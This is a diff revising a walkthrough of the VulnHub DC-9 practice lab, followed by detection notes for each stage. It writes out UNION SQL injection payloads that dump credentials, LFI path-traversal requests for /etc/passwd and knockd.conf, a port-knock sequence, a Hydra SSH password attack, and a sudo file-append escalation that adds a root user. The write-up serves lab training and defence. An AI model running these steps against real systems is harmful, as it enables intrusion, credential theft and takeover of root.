@@ -1,10 +1,10 @@
 ---
-title: "VulnHub DC-9: Blind SQLi to Port Knocking to Root via a Sudo File-Append Primitive"
-attack: [T1595.001, T1190, T1110.002, T1078, T1552.001, T1205.001, T1548.003]
-tools: [arp-scan, nmap, burp suite, crackstation, knockd/knock, hydra, ssh]
+title: "DC-9: UNION SQLi to Port Knocking to Root via a Sudo File-Append Tool"
+attack: [T1595.001, T1190, T1110.002, T1110.004, T1078, T1552.001, T1205.001, T1548.003]
+tools: [netdiscover, Nmap, Burp Suite, CrackStation, knock, Hydra, SSH, OpenSSL]
 ---
 
-# VulnHub DC-9: Blind SQLi to Port Knocking to Root via a Sudo File-Append Primitive
+# DC-9: UNION SQLi to Port Knocking to Root via a Sudo File-Append Tool
 
 ## Objective
 
@@ -13,122 +13,92 @@ VirtualBox host-only network against my own Kali attack box. One flag, root requ
 
 ## What I did
 
-1. Host discovery and a full scan:
+1. Found the target with a netdiscover ARP scan, added `192.168.56.121 dc9` to `/etc/hosts` and ran a service scan (`-A` covers Nmap's 1,000 most common ports):
    ```
-   arp-scan -l
    nmap -A dc9
    ```
-   Only one port open: 80/tcp (Apache 2.4.38), titled "Example.com - Staff Details". SSH (22/tcp)
-   showed as **filtered**, not closed — a strong early signal that it exists but is firewalled off
-   from direct access, which turned out to matter later.
+   Only port 80 was open (Apache 2.4.38, "Example.com - Staff Details"). Port 22 (SSH) was **filtered**, not closed, which means that a firewall was dropping the traffic. That mattered later.
 
-2. The site's **Search** page looks up staff by first/last name and returns results from a
-   database. Testing a single quote in the search field broke the query (confirmed via Burp,
-   submitting `' or 1=1--` returned every record instead of none) — classic SQL injection, and
-   since the page always renders the same "Search results" template either way, this behaves as a
-   blind/UNION-based injection rather than an error-based one.
+2. The site's **Search** page looks up staff by first or last name. In Burp Suite, searching for `' or 1=1--` returned every staff record, which confirmed SQL injection. The query results appear directly on the page, so this is in-band injection, not blind.
 
-3. Confirmed the column count and exploitability with a UNION-based payload:
+3. Found the number of columns with a UNION query:
    ```
-   search=' UNION SELECT NULL,NULL,NULL,NULL,NULL--
+   search=' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL
    ```
-   Five columns, no error — UNION injection confirmed directly in the rendered results.
+   Six columns matched, and the last one is shown on the page as "Email".
 
-4. Enumerated the database schema entirely through the UNION point, reading one piece of metadata
-   at a time via `information_schema`:
+4. Used that column to read `information_schema`, one item at a time:
    ```
-   ' UNION SELECT NULL,NULL,NULL,NULL,schema_name FROM information_schema.schemata#
-   ' UNION SELECT NULL,NULL,NULL,NULL,concat(table_name) FROM information_schema.tables WHERE table_schema='Staff'#
+   ' UNION SELECT NULL,NULL,NULL,NULL,NULL,schema_name FROM information_schema.schemata #
+   ' UNION SELECT NULL,NULL,NULL,NULL,NULL,concat(table_name) FROM information_schema.tables WHERE table_schema='Staff' #
+   ' UNION SELECT NULL,NULL,NULL,NULL,NULL,concat(table_name) FROM information_schema.tables WHERE table_schema='users' #
    ```
-   Found two tables of interest: `Staff.Users` (the staff directory shown on the site) and a
-   second, non-displayed table — `UserDetails` — sitting in the same schema.
+   There were two databases of interest: `Staff` (tables `StaffDetails` and `Users`) and `users` (table `UserDetails`).
 
-5. Dumped `Staff.Users`' credential columns directly through the injection:
+5. Read the login from `Staff.Users`:
    ```
-   ' UNION SELECT NULL,NULL,NULL,NULL,group_concat(username,"|",password) FROM Staff.Users#
+   ' UNION SELECT NULL,NULL,NULL,NULL,NULL,group_concat(username,"|",password) FROM Staff.Users #
    ```
-   Recovered an `admin` account with an MD5 hash. Cracked it instantly against an online hash
-   lookup service (CrackStation).
+   This returned `admin` with an unsalted MD5 hash, which CrackStation resolved at once.
 
-6. Logged into the site's admin area with the cracked credential. The admin panel exposes a
-   **Manage** page with a file-viewer feature (`manage.php?file=...`) — tested for local file
-   inclusion and confirmed it by reading `/etc/passwd` directly:
+6. Read the columns of `UserDetails` and dumped its usernames and passwords the same way. The passwords were in plain text.
+
+7. Logged in to the site as `admin`. The Manage page showed "File does not exist" at the bottom. I tested it for local file inclusion (LFI) with a `file` parameter:
    ```
    manage.php?file=../../../../etc/passwd
    ```
-   This revealed a long list of local accounts, matching the names already seen in the `Staff`
-   database — strongly suggesting credential reuse between the web app and real system accounts.
+   It returned the password file, with a long list of local accounts whose names matched the staff in the database.
 
-7. With arbitrary local file read as an authenticated admin, and SSH already flagged as
-   **filtered** rather than closed, checked for port-knocking configuration — a common VulnHub
-   DC-9 pattern — by reading `/etc/knockd.conf` the same way:
+8. SSH was filtered, so I checked whether the box used port knocking, by reading the configuration file of `knockd` through the same LFI:
    ```
    manage.php?file=../../../../etc/knockd.conf
    ```
-   This exposed the exact TCP sequence required to open (and close) SSH access via `knockd`.
+   It showed the exact sequence of ports that opens SSH.
 
-8. Performed the knock sequence from Kali to open SSH:
+9. Sent the knock sequence from Kali:
    ```
    knock dc9 7469 8475 9842
    ```
-   SSH (22/tcp) became reachable immediately afterward.
+   SSH was reachable from then on.
 
-9. Went back to the `UserDetails` table (found during schema enumeration) and dumped its own
-   username/password columns the same way as `Staff.Users`, recovering a much larger set of
-   plaintext-looking passwords for the real system accounts enumerated from `/etc/passwd`.
-
-10. Built a username list (from `/etc/passwd`) and a password list (from the `UserDetails` dump)
-    and ran Hydra against SSH:
+10. Put usernames and passwords from the database into two files and ran Hydra against SSH:
     ```
     hydra -L users.txt -P pass.txt ssh://dc9
     ```
-    Multiple valid account/password combinations came back on the first pass; a second,
-    broader pass turned up a fourth valid login as well.
+    Three logins worked: `joeyt`, `chandlerb` and `janitor`.
 
-11. SSH'd in as `janitor` first (one of the accounts the initial Hydra pass recovered) to confirm
-    the knock had genuinely opened SSH. A second, broader Hydra pass against the larger
-    `UserDetails` password set then recovered a fourth valid login, `fredf`. SSH'd in as `fredf`
-    and ran `sudo -l`, which showed a NOPASSWD rule on a custom binary:
+11. Logged in as `janitor`. The home directory contained a hidden folder, `.secrets-for-putin`.
+
+12. Ran Hydra again with a fourth username and password. All four logins worked, and the new one was `fredf`. The password that worked for `fredf` isn't the one stored for him in `UserDetails`.
+
+13. Logged in as `fredf`. `sudo -l` showed a NOPASSWD rule for a custom program:
     ```
     User fredf may run the following commands on dc-9:
         (root) NOPASSWD: /opt/devstuff/dist/test/test
     ```
-    Running the binary with no arguments showed its usage: `python test.py read append` — it's a
-    wrapper that reads a file and appends its contents to another file, both paths supplied by the
-    caller, running as root.
+    Run without arguments, it printed `Usage: python test.py read append`: it reads one file and appends its contents to another. Through `sudo`, it does that as root, with both paths chosen by the user.
 
-12. Abused this to append a new root-equivalent user into `/etc/passwd`, the same technique as
-    DC-4's `teehee` escalation but via a custom root-run file-append tool instead of `tee`:
+14. Used it to append a new user with root's user ID to `/etc/passwd`, the same idea as `teehee` on [DC-4](lab-dc4.md):
     ```
     openssl passwd -6 -salt hacker password123
     echo 'hacker:<generated hash>:0:0:root:/root:/bin/bash' > /tmp/hacker_entry
     sudo /opt/devstuff/dist/test/test /tmp/hacker_entry /etc/passwd
     su hacker
     ```
+    `whoami` returned `root`.
 
-13. `whoami` confirmed `root` immediately after `su hacker`.
-
-14. Confirmed root: `cd /root && cat theflag.txt` — the box's own closing message ("the last ever
-    challenge in the DC series"), no `flag{}`-style token to capture.
+15. Read `/root/theflag.txt`, which says that this is the last challenge in the DC series.
 
 ## What I found
 
-The longest chain in the series, with each stage unlocking the next entirely through
-reconnaissance rather than a public CVE:
+This was the longest chain in the series, and no step needed a public CVE:
 
-- An unauthenticated, UNION-based SQL injection on the staff search feature, exploitable with
-  nothing more than a browser/Burp — no automated tooling was even needed.
-- A weak MD5-hashed admin password, cracked instantly against a public rainbow-table service.
-- An authenticated LFI in the admin "Manage" file viewer, used first for recon (`/etc/passwd`)
-  and then to read the port-knocking daemon's own configuration file — effectively leaking the
-  "key" to its own firewall rule.
-- Filtered (not closed) SSH, opened only by the correct knock sequence — a security-through-
-  obscurity control that collapses the moment the knock sequence itself is readable.
-- A second, undisplayed database table holding plaintext-looking passwords for real system
-  accounts, reused directly for SSH.
-- A `sudo` rule permitting a custom root-run file-append utility with attacker-controlled source
-  and destination paths — functionally identical to DC-4's `teehee` escalation, just via a
-  bespoke binary instead of a standard coreutils tool.
+- The staff search was open to UNION-based SQL injection without a login. A browser and Burp Suite were enough.
+- The admin password was stored as an unsalted MD5 hash and was already in a public lookup table.
+- The admin area had an LFI, which exposed the list of accounts and the port-knocking sequence.
+- Port knocking hid SSH, but only for as long as the sequence stayed secret.
+- A second database held staff passwords in plain text, and several of them also worked for SSH.
+- A `sudo` rule let `fredf` append any file to any other file as root, which has the same effect as the `teehee` rule on DC-4.
 
 ## How I found it
 
@@ -167,56 +137,15 @@ reconnaissance rather than a public CVE:
 
 ## Detection
 
-- **Blind/UNION SQL injection on the search field:** any `search` parameter value containing SQL
-  keywords (`UNION`, `SELECT`, `information_schema`) or an unbalanced quote is unambiguous and
-  easy to signature at the WAF layer; the sheer number of distinct payloads sent from one source
-  in a short window during schema enumeration is itself a strong anomaly signal even without
-  payload inspection.
-- **Credential cracking:** an attacker-side offline step, not visible in target logs — password
-  policy (rejecting weak/MD5-only-hashed passwords) is the real control here.
-- **Authenticated LFI via the Manage file viewer:** a `file` parameter containing path-traversal
-  sequences (`../`) reaching outside the application's own directory should never occur from a
-  legitimate admin action — allow-listing permitted file paths server-side closes this off
-  entirely.
-- **Port-knock sequence exposure:** this is a structural weakness, not a logged event — the knock
-  sequence is a shared secret stored in a file an LFI can read, and port knocking should never be
-  relied on as a security boundary on its own, only as a minor layer alongside real
-  authentication/firewalling.
-- **Hydra brute force against SSH:** a burst of SSH auth failures for multiple usernames from one
-  source IP in a short window, immediately followed by a successful login, is a standard
-  `sshd` auth-log / `fail2ban` detection, independent of how the attacker got the password list.
-- **Sudo file-append privilege escalation:** a `sudo` rule permitting a custom binary to read and
-  write attacker-specified file paths as root is the real root cause; at runtime, any write to
-  `/etc/passwd` by a process that isn't a standard account-management tool is a high-confidence
-  signal, the same detection as DC-4's `teehee` escalation.
+- **SQL injection on the search field:** a `search` value with an unbalanced quote or keywords such as `UNION`, `SELECT` or `information_schema`. It is sent in a POST body, so this needs a WAF or application logging. Many different payloads from one source in a short time is a signal on its own.
+- **Hash cracking:** the target can't log this. The control is proper password storage: a unique salt and a slow hash such as Argon2id, never plain MD5.
+- **LFI:** a `file` parameter that contains `../` or an absolute path appears in the access log and is never a normal administrator action.
+- **Port knocking:** connection attempts to 7469, 8475 and 9842 in order, then an SSH login. The sequence is a shared secret in a file, so treat knocking as a minor extra layer, not as authentication.
+- **SSH password attack:** several usernames from one source in a short time, followed by successes, in the `sshd` log. When the attacker already has working passwords there may be very few failures, so look at the successes too.
+- **Sudo escalation:** `sudo` starting a program with `/etc/passwd` as an argument.
 
-A minimal Sigma rule, reused from DC-4 since the technique is identical in effect:
-
-```yaml
-title: Write to etc-passwd via a Non-Standard Process
-status: experimental
-description: Detects a process other than standard account-management tools writing to
-    /etc/passwd, consistent with a sudo-rule privilege escalation using an arbitrary
-    file-write-as-root primitive.
-logsource:
-    category: file_event
-    product: linux
-detection:
-    selection:
-        TargetFilename: '/etc/passwd'
-    filter:
-        Image|endswith:
-            - '/useradd'
-            - '/usermod'
-            - '/passwd'
-            - '/vipw'
-    condition: selection and not filter
-falsepositives:
-    - Configuration management tools (Ansible, Puppet) applying account changes
-level: high
-```
+The first Sigma rule in [DC-4](lab-dc4.md#detection) covers this step too, because the command `sudo` starts here also has `/etc/passwd` in its arguments.
 
 ## Tools used
 
-arp-scan, nmap, Burp Suite, a public MD5 hash-cracking service (CrackStation), `knock`/`knockd`,
-hydra, ssh, openssl (for generating the new password hash).
+netdiscover, Nmap, Burp Suite, CrackStation, `knock`, Hydra, SSH and OpenSSL (to generate the new password hash).
